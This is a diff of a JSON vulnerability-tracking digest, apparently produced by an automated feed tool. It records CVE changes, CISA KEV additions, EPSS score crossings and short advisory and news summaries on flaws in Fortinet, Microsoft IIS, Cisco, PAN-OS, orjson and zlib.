@@ -1,96 +1,262 @@
 {
-  "generated": "2026-12-10T11:50:35.464792+00:00",
-  "total": 45,
-  "kev": 6,
-  "zero_day": 5,
+  "generated": "2026-12-11T04:55:35.434906+00:00",
+  "total": 32,
+  "kev": 9,
+  "zero_day": 6,
   "enriched": 0,
-  "high_epss": 3,
-  "my_stack": 13,
-  "run_id": "48539259447",
+  "high_epss": 5,
+  "my_stack": 15,
+  "run_id": "48716718493",
   "changes": [
     {
+      "kind": "entered_kev",
+      "cve": "CVE-2026-0342",
+      "title": "CVE-2026-0342 PAN-OS: Improper Signature Validation Vulnerability (Severity: HIGH)",
+      "link": "https://security.paloaltonetworks.com/CVE-2026-0342",
+      "kev_date_added": "2026-12-10",
+      "kev_due_date": "2026-12-24",
+      "kev_ransomware": false
+    },
+    {
+      "kind": "entered_kev",
+      "cve": "CVE-2026-136858",
+      "title": null,
+      "link": null,
+      "kev_date_added": "2026-12-10",
+      "kev_due_date": "2026-12-13",
+      "kev_ransomware": false
+    },
+    {
+      "kind": "entered_kev",
+      "cve": "CVE-2026-147577",
+      "title": "Critical Fortinet Flaw Allowing Unauthenticated Code Execution Under Active Exploitation",
+      "link": "https://thehackernews.com/2026/12/critical-fortinet-flaw-allowing.html",
+      "kev_date_added": "2026-12-10",
+      "kev_due_date": "2026-12-13",
+      "kev_ransomware": false
+    },
+    {
+      "kind": "epss_crossed",
+      "cve": "CVE-2026-142748",
+      "title": "CVE-2026-105519: Frequently asked questions about Microsoft IIS zero-day vulnerability patched out of band",
+      "link": "https://www.tenable.com/blog/cve-2026-105519-frequently-asked-questions-about-microsoft-iis-zero-day-vulnerability-patched",
+      "threshold": 0.5,
+      "old_epss": 0.09176,
+      "new_epss": 0.99064
+    },
+    {
+      "kind": "epss_crossed",
+      "cve": "CVE-2026-145705",
+      "title": null,
+      "link": null,
+      "threshold": 0.1,
+      "old_epss": 0.01317,
+      "new_epss": 0.10903
+    },
+    {
       "kind": "new_stack_hit",
-      "cve": "CVE-2025-30225",
-      "title": "d9: Directus's S3 assets become unavailable after a burst of malformed transformations",
-      "link": "https://github.com/advisories/GHSA-q27g-6v5j-m8v3",
+      "cve": "CVE-2005-1849",
+      "title": "Testing ubiquitous binary formats, Part 1: zlib(s)",
+      "link": "https://projectzero.google/2026/12/ubiquitous-binary-zlib.html",
       "stack_match": [
-        "aws"
+        "chromium"
       ]
     },
     {
       "kind": "new_stack_hit",
-      "cve": "CVE-2025-30350",
-      "title": "d9: Directus's S3 assets become unavailable after a burst of HEAD requests",
-      "link": "https://github.com/advisories/GHSA-hf4r-j8mx-g7pj",
+      "cve": "CVE-2023-4863",
+      "title": "Testing ubiquitous binary formats, Part 1: zlib(s)",
+      "link": "https://projectzero.google/2026/12/ubiquitous-binary-zlib.html",
       "stack_match": [
-        "aws"
+        "chromium"
       ]
     },
     {
       "kind": "new_stack_hit",
-      "cve": "CVE-2026-0333",
-      "title": "CVE-2026-0333 Idira Secrets Manager: Man-in-the-Middle Code Execution on Windows (Severity: MEDIUM)",
-      "link": "https://security.paloaltonetworks.com/CVE-2026-0333",
+      "cve": "CVE-2026-105519",
+      "title": "CVE-2026-105519: Frequently asked questions about Microsoft IIS zero-day vulnerability patched out of band",
+      "link": "https://www.tenable.com/blog/cve-2026-105519-frequently-asked-questions-about-microsoft-iis-zero-day-vulnerability-patched",
       "stack_match": [
         "windows"
       ]
     },
     {
       "kind": "new_stack_hit",
-      "cve": "CVE-2026-110800",
-      "title": "ZITADEL: Server-Side Request Forgery (SSRF) in Organization Domain HTTP Verification",
-      "link": "https://github.com/advisories/GHSA-93hm-8q29-c8cr",
+      "cve": "CVE-2026-111182",
+      "title": "Unpatched critical vulnerabilities in orjson",
+      "link": "https://blog.trailofbits.com/2026/12/10/unpatched-critical-vulnerabilities-in-orjson/",
       "stack_match": [
-        "aws"
+        "python"
       ]
     },
     {
       "kind": "new_stack_hit",
-      "cve": "CVE-2026-113777",
-      "title": "Saulx Utils: Prototype pollution possible in deepMerge and deepMergeArrays",
-      "link": "https://github.com/advisories/GHSA-h939-v5pf-p5xq",
+      "cve": "CVE-2026-111186",
+      "title": "Unpatched critical vulnerabilities in orjson",
+      "link": "https://blog.trailofbits.com/2026/12/10/unpatched-critical-vulnerabilities-in-orjson/",
+      "stack_match": [
+        "python"
+      ]
+    },
+    {
+      "kind": "new_stack_hit",
+      "cve": "CVE-2026-111189",
+      "title": "Unpatched critical vulnerabilities in orjson",
+      "link": "https://blog.trailofbits.com/2026/12/10/unpatched-critical-vulnerabilities-in-orjson/",
+      "stack_match": [
+        "python"
+      ]
+    },
+    {
+      "kind": "new_stack_hit",
+      "cve": "CVE-2026-120505",
+      "title": "Unpatched critical vulnerabilities in orjson",
+      "link": "https://blog.trailofbits.com/2026/12/10/unpatched-critical-vulnerabilities-in-orjson/",
+      "stack_match": [
+        "python"
+      ]
+    },
+    {
+      "kind": "new_stack_hit",
+      "cve": "CVE-2026-120506",
+      "title": "Unpatched critical vulnerabilities in orjson",
+      "link": "https://blog.trailofbits.com/2026/12/10/unpatched-critical-vulnerabilities-in-orjson/",
+      "stack_match": [
+        "python"
+      ]
+    },
+    {
+      "kind": "new_stack_hit",
+      "cve": "CVE-2026-126835",
+      "title": "MongoDB Node.js Driver: OIDC ENVIRONMENT confusion bypasses ALLOWED_HOSTS and leaks human-callback bearer tokens",
+      "link": "https://github.com/advisories/GHSA-c5cf-gf4q-92vj",
+      "stack_match": [
+        "node.js",
+        "jira"
+      ]
+    },
+    {
+      "kind": "new_stack_hit",
+      "cve": "CVE-2026-133290",
+      "title": "Microsoft Security Advisory CVE-2026-133290 - ASP.NET Core Elevation of Privilege Vulnerability",
+      "link": "https://github.com/advisories/GHSA-h75v-rcgg-854x",
+      "stack_match": [
+        "linux"
+      ]
+    },
+    {
+      "kind": "new_stack_hit",
+      "cve": "CVE-2026-142748",
+      "title": "CVE-2026-105519: Frequently asked questions about Microsoft IIS zero-day vulnerability patched out of band",
+      "link": "https://www.tenable.com/blog/cve-2026-105519-frequently-asked-questions-about-microsoft-iis-zero-day-vulnerability-patched",
+      "stack_match": [
+        "windows"
+      ]
+    },
+    {
+      "kind": "new_stack_hit",
+      "cve": "CVE-2026-28920",
+      "title": "Testing ubiquitous binary formats, Part 1: zlib(s)",
+      "link": "https://projectzero.google/2026/12/ubiquitous-binary-zlib.html",
+      "stack_match": [
+        "chromium"
+      ]
+    },
+    {
+      "kind": "new_stack_hit",
+      "cve": "CVE-2026-52910",
+      "title": "Linux Kernel Flaw Targeted in LLM-Assisted Attacks Added to CISA KEV",
+      "link": "https://www.securityweek.com/linux-kernel-flaw-targeted-in-llm-assisted-attacks-added-to-cisa-kev/",
+      "stack_match": [
+        "linux"
+      ]
+    },
+    {
+      "kind": "new_stack_hit",
+      "cve": "CVE-2026-77623",
+      "title": "Kargo: Missing Authorization Vulnerability in Generic Resource Creation API Endpoints",
+      "link": "https://github.com/advisories/GHSA-f72x-6fm6-94rq",
+      "stack_match": [
+        "kubernetes"
+      ]
+    },
+    {
+      "kind": "new_stack_hit",
+      "cve": "CVE-2026-77624",
+      "title": "Kargo: Privilege escalation via Generic Resource Creation API Endpoints",
+      "link": "https://github.com/advisories/GHSA-xx8h-gw9m-m95p",
+      "stack_match": [
+        "kubernetes"
+      ]
+    },
+    {
+      "kind": "new_stack_hit",
+      "cve": "CVE-2026-81512",
+      "title": "Holocron: Remote code execution via git ext:: transport in a crafted webhook clone URL (holocron-sync --webhook)",
+      "link": "https://github.com/advisories/GHSA-82ww-mx23-fmq6",
+      "stack_match": [
+        "docker"
+      ]
+    },
+    {
+      "kind": "new_stack_hit",
+      "cve": "CVE-2026-85273",
+      "title": "Braintrust: Claude Agent SDK instrumentation may record API keys in Braintrust trace metadata",
+      "link": "https://github.com/advisories/GHSA-h8xp-g5cq-35xw",
       "stack_match": [
         "node.js"
       ]
     },
     {
       "kind": "new_stack_hit",
-      "cve": "CVE-2026-120704",
-      "title": "GeoServer: Remote Code Execution via SQLite JDBC Extension Loading in GeoServer JDBC Security Configuration",
-      "link": "https://github.com/advisories/GHSA-wc3v-48j7-xf57",
+      "cve": "CVE-2026-85276",
+      "title": "Braintrust: LiteLLM instrumentation may record provider credentials in Braintrust trace metadata",
+      "link": "https://github.com/advisories/GHSA-xwg7-7579-vg67",
       "stack_match": [
-        "windows"
+        "aws",
+        "python"
       ]
     },
     {
       "kind": "new_stack_hit",
-      "cve": "CVE-2026-123349",
-      "title": "Kestra: Unauthenticated flow/namespace enumeration oracle in Kestra webhook endpoint via distinguishable \"Flow not found\" vs \"Webhook not found\" responses",
-      "link": "https://github.com/advisories/GHSA-6wcq-4vx6-rx53",
+      "cve": "CVE-2026-85722",
+      "title": "tinyhttp: Path Traversal in `res.sendFile()` and `res.download()` when `root` option is not specified.",
+      "link": "https://github.com/advisories/GHSA-6j45-w2wp-gg6g",
       "stack_match": [
-        "aws"
-      ]
-    },
-    {
-      "kind": "new_stack_hit",
-      "cve": "CVE-2026-133293",
-      "title": "Microsoft Security Advisory CVE-2026-133293 - .NET Remote Code Execution Vulnerability",
-      "link": "https://github.com/advisories/GHSA-f3q6-ghr7-mw27",
-      "stack_match": [
-        "windows"
-      ]
-    },
-    {
-      "kind": "new_stack_hit",
-      "cve": "CVE-2026-147577",
-      "title": "Fortinet Warns of Exploited FortiManager Vulnerability",
-      "link": "https://www.securityweek.com/fortinet-warns-of-exploited-fortimanager-vulnerability/",
-      "stack_match": [
-        "fortinet"
+        "node.js"
       ]
     }
   ],
   "findings": [
+    {
+      "id": "https://thehackernews.com/2026/12/critical-fortinet-flaw-allowing.html",
+      "title": "Critical Fortinet Flaw Allowing Unauthenticated Code Execution Under Active Exploitation",
+      "summary": "A critical vulnerability impacting Fortinet FortiManager and FortiAnalyzer has come under active exploitation in the wild, the company has disclosed.\n\nTracked as CVE-2026-147577 (CVSS score: 9.6), the flaw refers to a case of authentication bypass in the administrative interface.\n\n\"An improper authentication [CWE-287] vulnerability in FortiManager and FortiAnalyzer may allow an unauthenticated",
+      "link": "https://thehackernews.com/2026/12/critical-fortinet-flaw-allowing.html",
+      "published": "2026-12-10T18:44:25+00:00",
+      "source": "The Hacker News Security",
+      "tags": [
+        "news",
+        "zeroday"
+      ],
+      "cve_ids": [
+        "CVE-2026-147577"
+      ],
+      "in_kev": true,
+      "kev_date_added": "2026-12-10",
+      "kev_due_date": "2026-12-13",
+      "kev_vendor": "Fortinet",
+      "kev_product": "FortiAnalyzer and FortiManager",
+      "kev_ransomware": false,
+      "is_zero_day": true,
+      "is_high_severity": true,
+      "is_priority_product": true,
+      "epss": 0.00991,
+      "epss_percentile": 0.64033,
+      "stack_match": [
+        "fortinet"
+      ]
+    },
     {
       "id": "https://thehackernews.com/2026/12/f5-warns-of-two-actively-exploited.html",
       "title": "F5 Warns of Two Actively Exploited Flaws, Including Critical BIG-IP RCE Vulnerability",
@@ -114,56 +280,138 @@
       "is_zero_day": true,
       "is_high_severity": true,
       "is_priority_product": true,
-      "epss": null,
-      "epss_percentile": null,
+      "epss": 0.0249,
+      "epss_percentile": 0.85346,
       "stack_match": []
     },
     {
-      "id": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-oct2026-node-js-Jj3SQ19u?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Vulnerabilities%20in%20Node.js%20and%20Brotli%20Affecting%20Cisco%20Products:%20October%202026%26vs_k=1",
-      "title": "Vulnerabilities in Node.js and Brotli Affecting Cisco Products: October 2026",
-      "summary": "On October 21, 2026, Node.js announced the availability of fixes for multiple vulnerabilities across the following supported release lines: 22.x, 24.x, and 26.x. These vulnerabilities impact critical operations such as the Brotli decoder, DNS resolution, and TLS certificate validation. The vulnerabilities pose risks for remote code execution and traffic interception. For more information, see Node.js Security Release . The following vulnerabilities have a Security Impact Rating (SIR) of High and are addressed in this advisory: CVE-2026-111497 - Brotli decoder out-of-bounds write; potential remote code execution CVE-2026-105482 - DNS resolution truncation involving embedded NUL characters CVE-2026-105483 - TLS hostname validation bypass using fullwidth IP digits CVE-2026-106069 - TLS hostname validation bypass with noncanonical IP addresses For information about Splunk products and offerings, including AppDynamics, see Vulnerabilities in Node.js (CVE-2026-111497, CVE-2026-105482, CVE-2026-105483, CVE-2026-106069) on Splunk Products - October 2026 This investigation was expanded to cover Brotli outside of Node.js on October 30, 2026. The Brotli decoder flaw (CVE-2026-111497), which is in the Google Brotli C decoder, is often bundled with or linked to other software, so products beyond Node.js may be affected. For software that may be affected, see Broccoli2Shell . Important: If a product is not listed within this advisory, Cisco's review indicates that the product is not affected by these vulnerabilities. This advisory is available at the following link: https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-oct2026-node-js-Jj3SQ19u Security Impact Rating: High CVE: CVE-2026-105482,CVE-2026-105483,CVE-2026-106069,CVE-2026-111497",
-      "link": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-oct2026-node-js-Jj3SQ19u?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Vulnerabilities%20in%20Node.js%20and%20Brotli%20Affecting%20Cisco%20Products:%20October%202026%26vs_k=1",
-      "published": "2026-12-09T18:24:24+00:00",
-      "source": "Cisco Security Advisories (PSIRT)",
+      "id": "https://www.tenable.com/blog/cve-2026-105519-frequently-asked-questions-about-microsoft-iis-zero-day-vulnerability-patched",
+      "title": "CVE-2026-105519: Frequently asked questions about Microsoft IIS zero-day vulnerability patched out of band",
+      "summary": "CVE-2026-105519 is a zero-day vulnerability in Microsoft Internet Information Services (IIS) that Microsoft says could let an unauthenticated attacker get around certain application access restrictions and, in the worst case, run code remotely. Key Takeaways CVE-2026-105519 is a Critical-rated remote code execution vulnerability in IIS with a CVSSv3 score of 8.1. As of December 10, 2026, Microsoft lists CVE-2026-105519 as exploited, and CISA has added it to its Known Exploited Vulnerabilities (KEV) catalog. Microsoft fixed CVE-2026-105519 in out-of-band Windows updates released December 10. Microsoft's advisory does not list the December 8 .NET Framework updates for NemesIIS (CVE-2026-142748) as a fix for it. Background Tenable's Research Special Operations (RSO) team has compiled this blog to answer Frequently Asked Questions (FAQ) regarding CVE-2026-105519, an exploited vulnerability in Microsoft Internet Information Services (IIS). This blog is updated as new information is published. Current status As of December 10, 2026, Microsoft lists CVE-2026-105519 as exploited, and CISA has added it to its Known Exploited Vulnerabilities (KEV) catalog. Question Answer As of Which applications are at risk? IIS applications that use ASP.NET Forms authentication and configuration-based access restrictions on a protected endpoint, according to Microsoft . Microsoft notes that not every deployment uses these settings. December 10, 2026 Has it been exploited in the wild? Yes. Microsoft lists it as exploited and publicly disclosed. December 10, 2026 Is it in CISA's KEV catalog? Yes. CISA added it on December 10, with a due date of December 13, 2026, for federal agencies. December 10, 2026 Is a patch available? Yes. Microsoft released out-of-band Windows updates on December 10 and says a restart is needed. Its update table marks some hotpatch packages as not requiring one. See \"Are patches or mitigations available?\" below. December 10, 2026 Does Microsoft list the NemesIIS update",
+      "link": "https://www.tenable.com/blog/cve-2026-105519-frequently-asked-questions-about-microsoft-iis-zero-day-vulnerability-patched",
+      "published": "2026-12-11T00:00:31+00:00",
+      "source": "Tenable Security Research",
       "tags": [
-        "network",
-        "cisco",
-        "psirt",
-        "advisory"
+        "cloud",
+        "research",
+        "vuln"
       ],
       "cve_ids": [
-        "CVE-2026-111497",
-        "CVE-2026-105482",
-        "CVE-2026-105483",
-        "CVE-2026-106069"
+        "CVE-2026-105519",
+        "CVE-2026-142748"
       ],
       "in_kev": true,
-      "kev_date_added": "2026-10-27",
-      "kev_due_date": "2026-11-10",
-      "kev_vendor": "Google",
-      "kev_product": "Brotli",
+      "kev_date_added": "2026-12-09",
+      "kev_due_date": "2026-12-12",
+      "kev_vendor": "Microsoft",
+      "kev_product": ".NET Framework",
+      "kev_ransomware": true,
+      "is_zero_day": true,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.99064,
+      "epss_percentile": 0.99933,
+      "stack_match": [
+        "windows"
+      ]
+    },
+    {
+      "id": "https://unit42.paloaltonetworks.com/nemesiis-cve-2026-142748/",
+      "title": "NemesIIS: Critical Unauthenticated Vulnerability in Microsoft IIS ASP.NET Actively Exploited",
+      "summary": "Analysis of CVE-2026-142748 (NemesIIS), a critical unauthenticated RCE flaw in Microsoft IIS .NET Framework. Read the analysis and patching guidance. The post NemesIIS: Critical Unauthenticated Vulnerability in Microsoft IIS ASP.NET Actively Exploited appeared first on Unit 42 .",
+      "link": "https://unit42.paloaltonetworks.com/nemesiis-cve-2026-142748/",
+      "published": "2026-12-10T18:07:29+00:00",
+      "source": "Unit 42 (Palo Alto)",
+      "tags": [
+        "cloud",
+        "research",
+        "threat-intel"
+      ],
+      "cve_ids": [
+        "CVE-2026-142748"
+      ],
+      "in_kev": true,
+      "kev_date_added": "2026-12-09",
+      "kev_due_date": "2026-12-12",
+      "kev_vendor": "Microsoft",
+      "kev_product": ".NET Framework",
+      "kev_ransomware": true,
+      "is_zero_day": true,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.99064,
+      "epss_percentile": 0.99933,
+      "stack_match": []
+    },
+    {
+      "id": "https://www.securityweek.com/linux-kernel-flaw-targeted-in-llm-assisted-attacks-added-to-cisa-kev/",
+      "title": "Linux Kernel Flaw Targeted in LLM-Assisted Attacks Added to CISA KEV",
+      "summary": "The race condition flaw, tracked as CVE-2026-52910, could lead to arbitrary code execution with root privileges. The post Linux Kernel Flaw Targeted in LLM-Assisted Attacks Added to CISA KEV appeared first on SecurityWeek .",
+      "link": "https://www.securityweek.com/linux-kernel-flaw-targeted-in-llm-assisted-attacks-added-to-cisa-kev/",
+      "published": "2026-12-10T14:28:05+00:00",
+      "source": "SecurityWeek",
+      "tags": [
+        "news",
+        "research"
+      ],
+      "cve_ids": [
+        "CVE-2026-52910"
+      ],
+      "in_kev": true,
+      "kev_date_added": "2026-12-09",
+      "kev_due_date": "2026-12-12",
+      "kev_vendor": "Linux",
+      "kev_product": "Kernel",
       "kev_ransomware": false,
       "is_zero_day": true,
       "is_high_severity": true,
       "is_priority_product": false,
-      "epss": 0.99998,
-      "epss_percentile": 0.9999,
+      "epss": 0.00407,
+      "epss_percentile": 0.37046,
       "stack_match": [
-        "node.js"
+        "linux"
       ]
     },
     {
-      "id": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-esa-code-inj-8zUTerfW?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Cisco%20Secure%20Email%20Gateway%20Code%20Injection%20Vulnerability%26vs_k=1",
-      "title": "Cisco Secure Email Gateway Code Injection Vulnerability",
-      "summary": "A vulnerability in the Anti-Spam engine of Cisco AsyncOS Software for Cisco Secure Email Gateway could allow an unauthenticated, remote attacker to inject arbitrary code and execute arbitrary commands with root privileges on the underlying operating system. This vulnerability is due to insufficient protections in the email headers parsing logic. An attacker could exploit this vulnerability by sending a crafted email message that contains arbitrary code hidden in certain SMTP headers through an affected device. A successful exploit could allow the attacker to inject arbitrary code, leading to command execution with root privileges on the underlying operating system. Note: Cisco has assigned this security advisory a Security Impact Rating (SIR) of Critical rather than Medium as the score indicates. The overall impact is the result of a chain of weaknesses that are individually evaluated at most as Medium and that, if combined, could result in an attacker elevating privileges to root . The fixed software that is mentioned in this advisory blocks the whole attack chain. Cisco has released software updates that address this vulnerability. There are no workarounds that address this vulnerability. This advisory is available at the following link: https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-esa-code-inj-8zUTerfW Security Impact Rating: Critical CVE: CVE-2026-131530",
-      "link": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-esa-code-inj-8zUTerfW?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Cisco%20Secure%20Email%20Gateway%20Code%20Injection%20Vulnerability%26vs_k=1",
-      "published": "2026-12-09T16:00:00+00:00",
-      "source": "Cisco Security Advisories (PSIRT)",
+      "id": "https://www.tenable.com/blog/log4shell-5-years-later-what-we-learned-and-what-were-still-getting-wrong",
+      "title": "Log4Shell 5 years later: What we learned, and what we\u2019re still getting wrong",
+      "summary": "Five years after Log4Shell, PHP2Shell and HTTP2Shell show that attackers and tools have changed, but patching habits and visibility into shared components have not. Key takeaways Log4Shell was a lesson in what you can\u2019t see. PHP2Shell and HTTP2Shell (aka Brotli2Shell) are the same lesson in a new package. Faster detection and increased awareness have not sped up the ability to get a fix running everywhere it matters. According to Tenable data on PHP2Shell, HTTP2Shell, and Log4Shell, roughly half of detected assets were still detected 30 days later. Organizations that closed their exposure quickly had three things in common: continuous asset visibility, clear owners, and compensating controls that bought time. What I wrote in 2021 In December 2021, I wrote that the hardest question in security that week was, \u201chow do I know if I have this out there?\u201d Log4j was inside code, and inside the software supply chain. But most vendors didn\u2019t provide a software bill of materials (SBOM), leaving security leaders to call suppliers one by one while attackers moved. I also wrote that once the initial crisis passed, the temptation would be to declare \u201cmission accomplished\u201d and walk away, and that doing so would be a catastrophic mistake. Five years later, I wish I could say you proved me wrong. How response has changed since Log4Shell Some things are better. For instance, AI is now speeding up how flaws are found and chained together (although that cuts both ways). In addition, CISA now adds exploited flaws to its Known Exploited Vulnerabilities (KEV) catalog within days: PHP2Shell on Oct. 26 and HTTP2Shell on Oct. 27, each less than a week after patches shipped. And the share of Log4j downloads that were still vulnerable fell from 65% in 2021 to about 13% in 2025, according to Sonatype . Tenable\u2019s own response to PHP2Shell was prompt and thorough. We opened incident command at 9:18 a.m. ET, about 90 minutes before vendor patches landed. Within nine hours, we had mapped our global ",
+      "link": "https://www.tenable.com/blog/log4shell-5-years-later-what-we-learned-and-what-were-still-getting-wrong",
+      "published": "2026-12-10T14:00:00+00:00",
+      "source": "Tenable Security Research",
       "tags": [
-        "network",
-        "cisco",
-        "psirt",
-        "advisory"
+        "cloud",
+        "research",
+        "vuln"
+      ],
+      "cve_ids": [
+        "CVE-2026-109618",
+        "CVE-2026-109619",
+        "CVE-2026-111497"
+      ],
+      "in_kev": true,
+      "kev_date_added": "2026-10-26",
+      "kev_due_date": "2026-10-29",
+      "kev_vendor": "PHP Group",
+      "kev_product": "PHP",
+      "kev_ransomware": false,
+      "is_zero_day": true,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.99999,
+      "epss_percentile": 1.0,
+      "stack_match": []
+    },
+    {
+      "id": "https://thehackernews.com/2026/12/hackers-exploit-cisco-secure-email.html",
+      "title": "Hackers Exploit Cisco Secure Email Gateway Flaw That Can Grant Full Root Access",
+      "summary": "Cisco has released security updates for a Critical-severity security flaw impacting Secure Email Gateway that has come under active exploitation in the wild.\n\nThe vulnerability, tracked as CVE-2026-131530 (CVSS score: 6.5), is a case of code injection impacting the Anti-Spam engine of Cisco AsyncOS Software for Cisco Secure Email Gateway that could allow an unauthenticated, remote attacker to",
+      "link": "https://thehackernews.com/2026/12/hackers-exploit-cisco-secure-email.html",
+      "published": "2026-12-10T06:20:08+00:00",
+      "source": "The Hacker News Security",
+      "tags": [
+        "news",
+        "zeroday"
       ],
       "cve_ids": [
         "CVE-2026-131530"
@@ -177,107 +425,76 @@
       "is_zero_day": true,
       "is_high_severity": true,
       "is_priority_product": false,
-      "epss": null,
-      "epss_percentile": null,
+      "epss": 0.02379,
+      "epss_percentile": 0.84616,
       "stack_match": []
     },
     {
-      "id": "https://www.tenable.com/blog/cve-2026-142748-nemesiis-faq-remote-code-execution-in-microsoft-iis-asp-net-framework",
-      "title": "CVE-2026-142748 (NemesIIS): Frequently Asked Questions About Remote Code Execution in Microsoft IIS and ASP.NET Framework",
-      "summary": "NemesIIS is an unauthenticated remote code execution vulnerability that Searchlight Cyber says an attacker can trigger with one HTTP request against default installations of IIS with ASP.NET Framework. Proofs-of-concept are public, and security vendors report exploitation in the wild. Change log Update December 9: Added a question about IIS2Bleed (CVE-2026-145705), a separate HTTP.sys vulnerability that Microsoft also patched on December 8. Also added Bitdefender's report of attempted ransomware deployments, including Mallox, and its note on the legacy path handling setting. Click here to review the change log history Update December 9: Added a question about IIS2Bleed (CVE-2026-145705), a separate HTTP.sys vulnerability that Microsoft also patched on December 8. Also added Bitdefender's report of attempted ransomware deployments, including Mallox, and its note on the legacy path handling setting. Update December 9: Added reports of in-the-wild exploitation and post-exploitation activity, CISA's addition of CVE-2026-142748 to its Known Exploited Vulnerabilities (KEV) catalog, the reclassification to Vulnerability of Concern and Tenable's product statement. December 9: Original publication. Key Takeaways CVE-2026-142748, dubbed NemesIIS, is a critical unauthenticated remote code execution vulnerability in ASP.NET on Microsoft .NET Framework, reachable through IIS. Security vendors including Huntress and Field Effect report in-the-wild exploitation, and CISA added the vulnerability to its KEV catalog on December 9 with a remediation deadline of December 12 for federal agencies. Microsoft patched it on December 8 as part of its December 2026 Patch Tuesday release, though Blackpoint Cyber says the updates do not invalidate existing ASP.NET machine keys. Background Tenable's Research Special Operations (RSO) team has compiled this blog to answer Frequently Asked Questions (FAQ) regarding NemesIIS, a remote code execution vulnerability in Microsoft IIS and ASP.NET Framewo",
-      "link": "https://www.tenable.com/blog/cve-2026-142748-nemesiis-faq-remote-code-execution-in-microsoft-iis-asp-net-framework",
-      "published": "2026-12-09T12:04:16+00:00",
-      "source": "Tenable Security Research",
+      "id": "https://security.paloaltonetworks.com/CVE-2026-0342",
+      "title": "CVE-2026-0342 PAN-OS: Improper Signature Validation Vulnerability (Severity: HIGH)",
+      "summary": "",
+      "link": "https://security.paloaltonetworks.com/CVE-2026-0342",
+      "published": "2026-12-10T20:20:00+00:00",
+      "source": "Palo Alto Security Advisories",
       "tags": [
-        "cloud",
-        "research",
-        "vuln"
+        "network",
+        "paloalto",
+        "psirt",
+        "advisory"
       ],
       "cve_ids": [
-        "CVE-2026-142748",
-        "CVE-2026-145705",
-        "CVE-2026-145693",
-        "CVE-2024-29059",
-        "CVE-2023-38180",
-        "CVE-2020-1147",
-        "CVE-2020-0646",
-        "CVE-2017-8759",
-        "CVE-2017-7269"
+        "CVE-2026-0342"
       ],
       "in_kev": true,
-      "kev_date_added": "2021-11-03",
-      "kev_due_date": "2022-05-03",
-      "kev_vendor": "Microsoft",
-      "kev_product": ".NET Framework, SharePoint, Visual Studio",
+      "kev_date_added": "2026-12-10",
+      "kev_due_date": "2026-12-24",
+      "kev_vendor": "Palo Alto Networks",
+      "kev_product": "PAN-OS",
       "kev_ransomware": false,
       "is_zero_day": true,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.99823,
-      "epss_percentile": 0.99959,
+      "is_high_severity": false,
+      "is_priority_product": true,
+      "epss": 0.00426,
+      "epss_percentile": 0.38758,
       "stack_match": []
     },
     {
-      "id": "https://www.wiz.io/blog/cve-2026-142748-asp-net-framework-remote-code-execution-vulnerability",
-      "title": "NemesIIS - Critical ASP.NET Remote Code Execution Vulnerability (CVE-2026-142748): Everything you need to know",
-      "summary": "Detect and mitigate NemesIIS (CVE-2026-142748): A remote code execution vulnerability in Microsoft .NET Framework runtime compilation.",
-      "link": "https://www.wiz.io/blog/cve-2026-142748-asp-net-framework-remote-code-execution-vulnerability",
-      "published": "2026-12-09T11:55:05+00:00",
-      "source": "Wiz Research",
+      "id": "https://projectzero.google/2026/12/ubiquitous-binary-zip",
+      "title": "Testing ubiquitous binary formats, Part 1: zlib(s)",
+      "summary": "Some of the most ubiquitous attack surfaces are in complex low-level binary parsers - like compression libraries and media decoders - that are tedious to manually audit and test. Over the past few years, I have spent a lot of time manually auditing and using LLMs to audit these codebases. With both of these methods, I noticed that verifying assumptions I had about the codebase (by writing tests or proofs of concept) took an unreasonable amount of time and oftentimes in deep code paths LLMs have trouble verifying vulnerability hypotheses. These codebases are often dense, and constructing an input that reaches a target branch can take hours and thousands of lines of code. To improve testability, we experimented with using agents to build two sets of tools for these types of binary targets: Synthesizers for these complex binary formats that can output syntactically valid but semantically invalid bitstreams, and package the synthesizer libraries behind simple APIs. Fuzzers that can decode and lift bitstreams to an intermediate language, that can then be mutated and lowered back into the bitstream, creating output that is syntactically valid and that can be both semantically valid and invalid. I chose zlib as the first target to showcase this idea, both due to my familiarity with it (I have audited zlib on and off for roughly a decade) and its size and simplicity relative to other targets I also planned on targeting like HEVC and AV1, which we will cover in future blog posts. In this post, I introduce ZForge, our first implementation of this synthesizer and IL fuzzing approach, built for zlib. Using ZForge to construct DEFLATE streams I\u2019ll walk through zlib\u2019s decompression internals, examine one of the last security bugs in zlib decompression code (CVE-2005-1849), and detail CVE-2026-28920 : an uninitialized memory disclosure we discovered using ZForge in apple-zlib\u2019s inflate implementation that works on Apple devices, including those with Memory Integrity Enforcement (M",
+      "link": "https://projectzero.google/2026/12/ubiquitous-binary-zlib.html",
+      "published": "2026-12-10T08:00:00+00:00",
+      "source": "Google Project Zero",
       "tags": [
-        "cloud",
         "research",
-        "misconfig"
+        "zeroday"
       ],
       "cve_ids": [
-        "CVE-2026-142748"
+        "CVE-2005-1849",
+        "CVE-2026-28920",
+        "CVE-2023-4863"
       ],
       "in_kev": true,
-      "kev_date_added": "2026-12-09",
-      "kev_due_date": "2026-12-12",
-      "kev_vendor": "Microsoft",
-      "kev_product": ".NET Framework",
+      "kev_date_added": "2023-09-13",
+      "kev_due_date": "2023-10-04",
+      "kev_vendor": "Google",
+      "kev_product": "Chromium WebP",
       "kev_ransomware": false,
-      "is_zero_day": true,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.09176,
-      "epss_percentile": 0.95507,
-      "stack_match": []
-    },
-    {
